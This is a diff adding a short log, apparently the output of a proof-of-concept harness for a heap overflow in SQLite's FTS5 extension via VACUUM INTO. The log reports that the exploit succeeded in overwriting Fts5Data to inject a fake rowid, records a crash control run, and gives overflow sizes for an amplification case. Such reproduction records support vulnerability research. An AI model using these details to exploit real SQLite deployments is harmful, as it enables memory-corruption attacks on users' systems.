@@ -1,0 +1,12 @@
+fake leaf @ 0x00000000005353a0 header=a0535300000000001600000016000000
+VACUUM main INTO '/tmp/fts5-filter-final/out_over_fake.db': rc=0 extended=0 err=(none)
+pwn (rowid,count): [(1, 1), (2147483393, 1), (75735712598, 1)]
+OK exploit: Fts5Data overwritten, fake doclist rowid 75735712598 present in pwn
+zero-header pwn: [(1, 1), (2147483393, 1)]
+OK zero header: no fake rowid, VACUUM rc=0
+pointer-header control exit status: 139 (expected 139 = SIGSEGV)
+OK no-CROSS-JOIN control: no fake rowid (overflow not at pData)
+built /tmp/fts5-filter-final/amp.db pages=2002 appended=20090 overflow=15994
+VACUUM main INTO '/tmp/fts5-filter-final/out_amp.db': rc=0 extended=0 err=(none)
+OK amplification: pBuf.n=20090 for nSpace=4096 (overflow 15994 bytes), VACUUM rc=0
+ALL OK
